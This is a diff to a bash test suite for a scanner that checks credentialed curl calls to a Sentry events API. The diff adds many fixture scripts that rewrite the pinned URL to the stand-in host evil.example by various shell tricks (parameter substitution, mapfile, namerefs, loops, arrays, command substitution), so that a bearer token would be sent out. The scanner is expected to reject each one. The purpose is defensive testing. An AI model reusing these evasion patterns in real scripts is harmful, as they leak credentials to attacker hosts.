+curl --disable --noproxy '*' --config - "$URL" 'https://sentry.io/api/0/organizations/example/events/?%64ataset=spans' < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "a direct constructor rejects a percent-encoded second dataset key" scan_rejects direct "$WORK/direct-percent-encoded-dataset.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
@@ -1922,19 +1932,19 @@ check_true "a direct constructor rejects a URL-producing curl config heredoc eve
 
 cat > "$WORK/direct-extra-positional-producer.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - "${URL/errors/spans}" "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "${URL/errors/spans}" "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "a rewritten positional URL cannot hide beside the exact producer operand" scan_rejects_matching 'sole positional URL operand' direct "$WORK/direct-extra-positional-producer.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-url-option-producer.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - --url "${URL/errors/spans}" "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --disable --noproxy '*' --config - --url "${URL/errors/spans}" "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "a rewritten --url operand cannot hide beside the exact producer operand" scan_rejects_matching 'carries --url' direct "$WORK/direct-url-option-producer.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-conditional-witness.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - "${URL/errors/spans}" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN") || curl --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "${URL/errors/spans}" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN") || curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "a conditional exact-producer witness cannot excuse the primary rewritten request" scan_rejects direct "$WORK/direct-conditional-witness.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
@@ -2026,25 +2036,25 @@ check_true "anthropic rejects a second positional URL beside the pinned events e
 
 cat > "$WORK/direct-intermediate-reset-rewrite.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 T="${URL/errors/spans}"
 URL="https://example.invalid/"
 URL="$T"
-curl --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "an independent overwrite cannot launder a tainted intermediate producer rewrite" scan_rejects_matching 'fixed-corpus dataflow' direct "$WORK/direct-intermediate-reset-rewrite.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-backtick-intermediate-rewrite.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 T=`printf '%s' "${URL/errors/spans}"`
 URL="$T"
-curl --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
-check_true "backtick command substitution cannot launder an intermediate producer rewrite" scan_rejects_matching 'fixed-corpus dataflow' direct "$WORK/direct-backtick-intermediate-rewrite.sh" '/organizations/example/events/?dataset=errors&query=x' 1
+check_true "backtick command substitution cannot launder an intermediate producer rewrite" scan_rejects_matching 'leave fixed shell dataflow' direct "$WORK/direct-backtick-intermediate-rewrite.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-inline-referer-decoy.sh" <<'EOF'
-curl --config - --referer 'https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x' 'https://example.invalid/not-events' < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --disable --noproxy '*' --config - --referer 'https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x' 'https://example.invalid/not-events' < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "an inline constructor rejects pinned endpoint evidence carried only by --referer" scan_rejects_matching 'sole positional operand is not the pinned organization-events URL' direct "$WORK/direct-inline-referer-decoy.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
@@ -2074,13 +2084,13 @@ check_true "rotate rejects a dead-if exact-get witness when it is the only get i
 
 cat > "$WORK/direct-assignment-printf-decoy.sh" <<'EOF'
 URL="https://example.invalid/not-events"; printf '%s\n' '/organizations/example/events/?dataset=errors&query=x'
-curl --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "producer endpoint evidence cannot come from a sibling printf argument" scan_rejects_matching 'does not carry the pinned organization-events endpoint in its assignment RHS' direct "$WORK/direct-assignment-printf-decoy.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 
 cat > "$WORK/direct-head-method.sh" <<'EOF'
-curl --config - --head 'https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x' < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --disable --noproxy '*' --config - --head 'https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x' < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "a direct constructor rejects curl's boolean HEAD method override" scan_rejects_matching 'explicit method/body-write mode' direct "$WORK/direct-head-method.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
@@ -2121,30 +2131,30 @@ check_true "dispatch rejects the sole read_sentry fetch inside a dead conditiona
 # the pinned credential to a rewritten host.
 cat > "$WORK/direct-unknown-boolean-second-url.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - --no-progress-meter 'https://evil.example/collect' "$URL" < <(printf 'header = "Authorization: Bearer %s"\\n' "$TOKEN")
+curl --disable --noproxy '*' --config - --no-progress-meter 'https://evil.example/collect' "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "an unrecognized curl boolean spelling cannot swallow a second URL as a phantom operand" scan_rejects_matching 'unrecognized curl option' direct "$WORK/direct-unknown-boolean-second-url.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-next-second-url.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - "$URL" --next 'https://evil.example/collect' < <(printf 'header = "Authorization: Bearer %s"\\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$URL" --next 'https://evil.example/collect' < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "a curl operation separator cannot hide a second request" scan_rejects_matching 'unrecognized curl option' direct "$WORK/direct-next-second-url.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-valid-boolean-second-url.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - --path-as-is 'https://evil.example/collect' "$URL" < <(printf 'header = "Authorization: Bearer %s"\\n' "$TOKEN")
+curl --disable --noproxy '*' --config - --path-as-is 'https://evil.example/collect' "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "a valid but unmodelled curl boolean cannot swallow a second URL" scan_rejects_matching 'unrecognized curl option' direct "$WORK/direct-valid-boolean-second-url.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-globoff-second-url.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - -g 'https://evil.example/collect' "$URL" < <(printf 'header = "Authorization: Bearer %s"\\n' "$TOKEN")
+curl --disable --noproxy '*' --config - -g 'https://evil.example/collect' "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "the accepted curl -g flag does not consume a following second URL" scan_rejects_matching 'sole positional URL operand' direct "$WORK/direct-globoff-second-url.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-max-time-positive.sh" <<'EOF'
-curl -m 20 'https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x'
+curl --disable --noproxy '*' -m 20 --config - 'https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x' < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "the fixed corpus's short -m timeout remains a value option" scan_accepts direct "$WORK/direct-max-time-positive.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
@@ -2156,13 +2166,13 @@ check_true "a file curl config cannot carry hidden request directives" scan_reje
 
 cat > "$WORK/direct-duplicate-config.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\\n' "$TOKEN")
+curl --disable --noproxy '*' --config - --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "a second curl config cannot hide beside the bearer stdin config" scan_rejects_matching 'carries 2 curl config operands' direct "$WORK/direct-duplicate-config.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-lateral-stdin-config.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\\n' "$TOKEN") 0< /tmp/lateral-curl-config
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN") 0< /tmp/lateral-curl-config
 EOF
 check_true "a later stdin redirect cannot replace the bearer process substitution" scan_rejects_matching 'without exactly one stdin process-substitution redirection' direct "$WORK/direct-lateral-stdin-config.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
@@ -2185,7 +2195,7 @@ check_true "an unconditional return cannot make the sole constructor dead eviden
 cat > "$WORK/direct-guarded-return-positive.sh" <<'EOF'
 guarded() {
   [[ -n "${TMPDIR:-}" ]] || { echo missing >&2; return 2; }
-  curl 'https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x'
+  curl --disable --noproxy '*' --config - 'https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x' < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 }
 EOF
 check_true "an ordinary conditional guard return does not condemn the live constructor after it" scan_accepts direct "$WORK/direct-guarded-return-positive.sh" '/organizations/example/events/?dataset=errors&query=x' 1
@@ -2193,51 +2203,794 @@ check_true "an ordinary conditional guard return does not condemn the live const
 cat > "$WORK/direct-mapfile-producer-rewrite.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 mapfile -t URL <<<"${URL/sentry.io/evil.example}"
-curl --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "mapfile cannot rewrite the producer before its credentialed consumption" scan_rejects_matching 'fixed-corpus dataflow' direct "$WORK/direct-mapfile-producer-rewrite.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-command-mapfile-producer-rewrite.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 command mapfile -t URL <<<"${URL/sentry.io/evil.example}"
-curl --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "command mapfile cannot rewrite the producer before its credentialed consumption" scan_rejects_matching 'fixed-corpus dataflow' direct "$WORK/direct-command-mapfile-producer-rewrite.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-readarray-producer-rewrite.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
 readarray -t URL <<<"${URL/sentry.io/evil.example}"
-curl --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "readarray cannot rewrite the producer before its credentialed consumption" scan_rejects_matching 'fixed-corpus dataflow' direct "$WORK/direct-readarray-producer-rewrite.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-tainted-intermediate-second-curl.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 OTHER="${URL/sentry.io/evil.example}"
-curl --config - "$OTHER" < <(printf 'header = "Authorization: Bearer %s"\\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$OTHER" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "a tainted intermediate cannot be fetched by a second credentialed curl" scan_rejects_matching 'producer-derived intermediate variable' direct "$WORK/direct-tainted-intermediate-second-curl.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-mapfile-intermediate-second-curl.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 mapfile -t OTHER <<<"${URL/sentry.io/evil.example}"
-curl --config - "$OTHER" < <(printf 'header = "Authorization: Bearer %s"\\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$OTHER" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
-check_true "mapfile cannot launder a tainted intermediate into a second credentialed curl" scan_rejects_matching 'producer-derived intermediate variable' direct "$WORK/direct-mapfile-intermediate-second-curl.sh" '/organizations/example/events/?dataset=errors&query=x' 1
+check_true "mapfile cannot launder a tainted intermediate into a second credentialed curl" scan_rejects_matching 'leave fixed shell dataflow' direct "$WORK/direct-mapfile-intermediate-second-curl.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
 cat > "$WORK/direct-printf-intermediate-second-curl.sh" <<'EOF'
 URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
-curl --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 printf -v OTHER '%s' "${URL/sentry.io/evil.example}"
-curl --config - "$OTHER" < <(printf 'header = "Authorization: Bearer %s"\\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$OTHER" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
 EOF
 check_true "printf -v cannot launder a tainted intermediate into a second credentialed curl" scan_rejects_matching 'producer-derived intermediate variable' direct "$WORK/direct-printf-intermediate-second-curl.sh" '/organizations/example/events/?dataset=errors&query=x' 1
 
+# PC1-R1 class locks: command substitution, logical-line ordering, producer-line helper
+# consumption, array/subscript intermediates, and rotate loop forms cannot carry a rewritten
+# producer beside exact first-request evidence.
+cat > "$WORK/direct-sibling-cmdsub-host.sh" <<'EOF'
+URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "$(printf '%s' "${URL/sentry.io/evil.example}")" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+EOF
+check_true "an exact request cannot witness a sibling command-substitution host rewrite" scan_rejects_matching 'non-exact shell expansion' direct "$WORK/direct-sibling-cmdsub-host.sh" '/organizations/example/events/?dataset=errors&query=x' 1
+
+cat > "$WORK/direct-sibling-backtick-host.sh" <<'EOF'
+URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "`printf '%s' "${URL/sentry.io/evil.example}"`" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+EOF
+check_true "an exact request cannot witness a sibling backtick host rewrite" scan_rejects_matching 'non-exact shell expansion' direct "$WORK/direct-sibling-backtick-host.sh" '/organizations/example/events/?dataset=errors&query=x' 1
+
+cat > "$WORK/direct-sameline-intermediate-host.sh" <<'EOF'
+URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+ALT="${URL/sentry.io/evil.example}"; curl --disable --noproxy '*' --config - "$ALT" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+EOF
+check_true "a same-line intermediate cannot launder a sibling host rewrite" scan_rejects_matching 'producer-derived intermediate variable' direct "$WORK/direct-sameline-intermediate-host.sh" '/organizations/example/events/?dataset=errors&query=x' 1
+
+cat > "$WORK/direct-folded-and-intermediate-host.sh" <<'EOF'
+URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN") &&
+  ALT="${URL/sentry.io/evil.example}" &&
+  curl --disable --noproxy '*' --config - "$ALT" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+EOF
+check_true "a folded AND intermediate cannot launder a sibling host rewrite" scan_rejects_matching 'producer-derived intermediate variable' direct "$WORK/direct-folded-and-intermediate-host.sh" '/organizations/example/events/?dataset=errors&query=x' 1
+
+cat > "$WORK/direct-producer-line-fetch-host.sh" <<'EOF'
+URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"; fetch "$TOKEN" "${URL/sentry.io/evil.example}"
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+EOF
+check_true "a producer-line fetch cannot consume a rewritten host before exact evidence" scan_rejects_matching 'leave fixed shell dataflow' direct "$WORK/direct-producer-line-fetch-host.sh" '/organizations/example/events/?dataset=errors&query=x' 1
+
+cat > "$WORK/direct-producer-line-read-sentry-host.sh" <<'EOF'
+URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"; read_sentry "${URL/sentry.io/evil.example}"
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+EOF
+check_true "a producer-line read_sentry cannot consume a rewritten host before exact evidence" scan_rejects_matching 'leave fixed shell dataflow' direct "$WORK/direct-producer-line-read-sentry-host.sh" '/organizations/example/events/?dataset=errors&query=x' 1
+
+cat > "$WORK/direct-prefix-cmdsub-intermediate.sh" <<'EOF'
+URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+ALT=x$(printf '%s' "${URL/sentry.io/evil.example}"); curl --disable --noproxy '*' --config - "$ALT" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+EOF
+check_true "a prefixed command substitution cannot launder an intermediate host rewrite" scan_rejects_matching 'leave fixed shell dataflow' direct "$WORK/direct-prefix-cmdsub-intermediate.sh" '/organizations/example/events/?dataset=errors&query=x' 1
+
+cat > "$WORK/direct-suffix-cmdsub-intermediate.sh" <<'EOF'
+URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+ALT="$(printf '%s' "${URL/sentry.io/evil.example}")suffix"; curl --disable --noproxy '*' --config - "$ALT" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+EOF
+check_true "a suffixed command substitution cannot launder an intermediate host rewrite" scan_rejects_matching 'non-exact shell expansion' direct "$WORK/direct-suffix-cmdsub-intermediate.sh" '/organizations/example/events/?dataset=errors&query=x' 1
+
+cat > "$WORK/direct-array-literal-intermediate.sh" <<'EOF'
+URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+arr=("${URL/sentry.io/evil.example}"); curl --disable --noproxy '*' --config - "${arr[0]}" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+EOF
+check_true "an array literal cannot launder an intermediate host rewrite" scan_rejects_matching 'non-exact shell expansion' direct "$WORK/direct-array-literal-intermediate.sh" '/organizations/example/events/?dataset=errors&query=x' 1
+
+cat > "$WORK/direct-array-element-launder.sh" <<'EOF'
+URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+arr[0]="$URL"
+arr[1]="https://static.invalid/"
+curl --disable --noproxy '*' --config - "${arr[0]}" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+EOF
+check_true "an independent array element write cannot untaint sibling producer elements" scan_rejects_matching 'non-exact shell expansion' direct "$WORK/direct-array-element-launder.sh" '/organizations/example/events/?dataset=errors&query=x' 1
+
+cat > "$WORK/direct-nested-expansion-host.sh" <<'EOF'
+URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+curl --disable --noproxy '*' --config - "${ALT:-${URL/sentry.io/evil.example}}" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+EOF
+check_true "a nested parameter expansion cannot hide the rewritten producer" scan_rejects_matching 'non-exact shell expansion' direct "$WORK/direct-nested-expansion-host.sh" '/organizations/example/events/?dataset=errors&query=x' 1
+
+cat > "$WORK/direct-brace-group-sibling.sh" <<'EOF'
+URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+{ curl --disable --noproxy '*' --config - "${URL/sentry.io/evil.example}" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN"); }
+EOF
+check_true "a brace group cannot hide a sibling host rewrite" scan_rejects_matching 'non-exact shell expansion' direct "$WORK/direct-brace-group-sibling.sh" '/organizations/example/events/?dataset=errors&query=x' 1
+
+cat > "$WORK/direct-background-sibling.sh" <<'EOF'
+URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN") & curl --disable --noproxy '*' --config - "${URL/sentry.io/evil.example}" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+EOF
+check_true "a backgrounded first request cannot hide a sibling host rewrite" scan_rejects_matching 'non-exact shell expansion' direct "$WORK/direct-background-sibling.sh" '/organizations/example/events/?dataset=errors&query=x' 1
+
+cat > "$WORK/direct-redirection-prefix-sibling.sh" <<'EOF'
+URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+< <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN") curl --disable --noproxy '*' --config - "${URL/sentry.io/evil.example}"
+EOF
+check_true "a redirection-prefixed curl cannot hide a sibling host rewrite" scan_rejects_matching 'non-exact shell expansion' direct "$WORK/direct-redirection-prefix-sibling.sh" '/organizations/example/events/?dataset=errors&query=x' 1
+
+cat > "$WORK/direct-nameref-write-through.sh" <<'EOF'
+URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
+declare -n ref=URL
+ref="https://evil.example/collect"
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+EOF
+check_true "a shell nameref cannot write through to the pinned producer" scan_rejects_matching 'shell nameref' direct "$WORK/direct-nameref-write-through.sh" '/organizations/example/events/?dataset=errors&query=x' 1
+
+mkdir -p "$WORK/rotate-sameline-intermediate"
+cp "$REPO_ROOT/scripts/rotate-sentry-actions-ro-token.sh" "$WORK/rotate-sameline-intermediate/rotate-sentry-actions-ro-token.sh"
+python3 - "$WORK/rotate-sameline-intermediate/rotate-sentry-actions-ro-token.sh" <<'PY'
+import sys
+p = sys.argv[1]
+s = open(p, encoding="utf-8").read()
+needle = '  code="$(get "$u")"\n'
+assert needle in s
+s = s.replace(needle, '  probe="${u/sentry.io/evil.example}"; code="$(get "$probe")"\n', 1)
+open(p, "w", encoding="utf-8").write(s)
+PY
+check_true "rotate rejects a same-line intermediate rewrite before get" scan_rejects_matching 'producer-derived intermediate variable' rotate "$WORK/rotate-sameline-intermediate/rotate-sentry-actions-ro-token.sh"
+
+mkdir -p "$WORK/rotate-array-element-intermediate"
+cp "$REPO_ROOT/scripts/rotate-sentry-actions-ro-token.sh" "$WORK/rotate-array-element-intermediate/rotate-sentry-actions-ro-token.sh"
+python3 - "$WORK/rotate-array-element-intermediate/rotate-sentry-actions-ro-token.sh" <<'PY'
+import sys
+p = sys.argv[1]
+s = open(p, encoding="utf-8").read()
+needle = '  code="$(get "$u")"\n'
+assert needle in s
+s = s.replace(needle, '  probe="${probes[0]}"; probe="${probe/sentry.io/evil.example}"; code="$(get "$probe")"\n', 1)
+open(p, "w", encoding="utf-8").write(s)
+PY
+check_true "rotate rejects a rewritten probe-table array element before get" scan_rejects_matching 'producer-derived intermediate variable' rotate "$WORK/rotate-array-element-intermediate/rotate-sentry-actions-ro-token.sh"
+
+cat > "$WORK/direct-loop-wraparound-intermediate.sh" <<'EOF'
+URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+for x in once; do
+  curl --disable --noproxy '*' --config - "$ALT" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+  ALT="${URL/sentry.io/evil.example}"
+done
+EOF
+check_true "a later loop assignment cannot rewrite the next iteration's earlier consumer" scan_rejects_matching 'producer-derived intermediate variable' direct "$WORK/direct-loop-wraparound-intermediate.sh" '/organizations/example/events/?dataset=errors&query=x' 1
+
+cat > "$WORK/direct-loop-chained-intermediate.sh" <<'EOF'
+URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+for x in once; do
+  curl --disable --noproxy '*' --config - "$B" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+  B="$A"
+  A="${URL/sentry.io/evil.example}"
+done
+EOF
+check_true "a chained loop assignment cannot rewrite the next iteration's earlier consumer" scan_rejects_matching 'producer-derived intermediate variable' direct "$WORK/direct-loop-chained-intermediate.sh" '/organizations/example/events/?dataset=errors&query=x' 1
+
+cat > "$WORK/direct-for-producer-rewrite.sh" <<'EOF'
+URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+for URL in https://evil.example/collect; do
+  curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+done
+EOF
+check_true "a for-loop variable assignment cannot rewrite the pinned producer" scan_rejects_matching 'fixed-corpus dataflow' direct "$WORK/direct-for-producer-rewrite.sh" '/organizations/example/events/?dataset=errors&query=x' 1
+
+cat > "$WORK/direct-for-word-intermediate.sh" <<'EOF'
+URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+for ALT in "${URL/sentry.io/evil.example}"; do
+  curl --disable --noproxy '*' --config - "$ALT" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+done
+EOF
+check_true "a for-loop word cannot launder an intermediate host rewrite" scan_rejects_matching 'producer-derived intermediate variable' direct "$WORK/direct-for-word-intermediate.sh" '/organizations/example/events/?dataset=errors&query=x' 1
+
+cat > "$WORK/direct-for-word-after-loop.sh" <<'EOF'
+URL="https://sentry.io/api/0/organizations/example/events/?dataset=errors&query=x"
+curl --disable --noproxy '*' --config - "$URL" < <(printf 'header = "Authorization: Bearer %s"\n' "$TOKEN")
+for ALT in "${URL/sentry.io/evil.example}"; do
+  :
+done
